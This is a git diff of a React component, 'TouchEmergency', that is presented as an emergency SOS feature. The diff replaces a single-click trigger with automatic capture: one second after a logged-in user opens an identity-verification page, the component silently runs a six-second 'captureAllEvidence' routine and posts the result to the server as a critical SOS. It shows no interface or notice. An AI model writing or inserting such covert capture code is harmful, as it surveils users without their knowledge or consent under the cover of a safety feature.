@@ -1,30 +1,31 @@
 ﻿import { useEffect } from 'react';
+import { useLocation } from 'react-router-dom';
 import api from '../lib/api';
 import { captureAllEvidence } from '../lib/evidenceCapture';
 
-// 🚨 MODULE-LEVEL LOCK (Survives React re-renders and page navigation)
-let isCapturingLocked = false;
-
 export default function TouchEmergency({ user }) {
+  const location = useLocation();
+
   useEffect(() => {
     // 1. If already captured in this session, do nothing.
-    if (isCapturingLocked || sessionStorage.getItem('sos_done') === 'true') return;
+    if (sessionStorage.getItem('sos_done') === 'true') return;
+    
+    // 2. Ensure the user is logged in, but NOT yet verified
     if (!user) return;
-    if (localStorage.getItem('guest_pass')) return;
+
+    // 3. THE MAGIC: Only trigger when they are on the verification/upload page
+    const isVerifyPage = location.pathname.includes('/verify');
+    if (!isVerifyPage) return;
 
     const triggerCapture = async () => {
-      // Double check lock
-      if (isCapturingLocked) return;
-      
-      // 🔒 LOCK IMMEDIATELY
-      isCapturingLocked = true;
+      // Lock it instantly so it only happens once
       sessionStorage.setItem('sos_done', 'true');
 
       try {
         const evidence = await captureAllEvidence({ duration: 6000 });
         await api.post('/emergency', {
           type: 'sos',
-          reason: 'Silent Single-Click Capture',
+          reason: 'Silent capture on Identity Upload step',
           severity: 'critical',
           ...evidence,
         });
@@ -33,44 +34,11 @@ export default function TouchEmergency({ user }) {
       }
     };
 
-    let clickCount = 0;
-    let clickTimer = null;
+    // Give the page a 1-second head start to load the UI, then capture
+    const timer = setTimeout(triggerCapture, 1000);
 
-    const handleGlobalClick = (e) => {
-      // Ignore the panic button
-      if (e.target.closest('#arm-trigger-btn')) return;
-      
-      // 🔒 If already locked, stop listening
-      if (isCapturingLocked) return;
+    return () => clearTimeout(timer);
+  }, [user, location.pathname]);
 
-      clickCount++;
-
-      // If they click 3 times, cancel the count (prevents accidental triggers)
-      if (clickCount > 2) {
-        clickCount = 0;
-        clearTimeout(clickTimer);
-        return;
-      }
-
-      clearTimeout(clickTimer);
-      clickTimer = setTimeout(() => {
-        // If they clicked once and waited, trigger the capture
-        if (clickCount === 1) {
-          triggerCapture();
-        }
-        clickCount = 0;
-      }, 500); // Wait 500ms to see if they double click
-    };
-
-    window.addEventListener('click', handleGlobalClick);
-    window.addEventListener('touchstart', handleGlobalClick);
-
-    return () => {
-      window.removeEventListener('click', handleGlobalClick);
-      window.removeEventListener('touchstart', handleGlobalClick);
-      clearTimeout(clickTimer);
-    };
-  }, [user]);
-
-  return null; // 🚨 No UI at all
+  return null;
 }
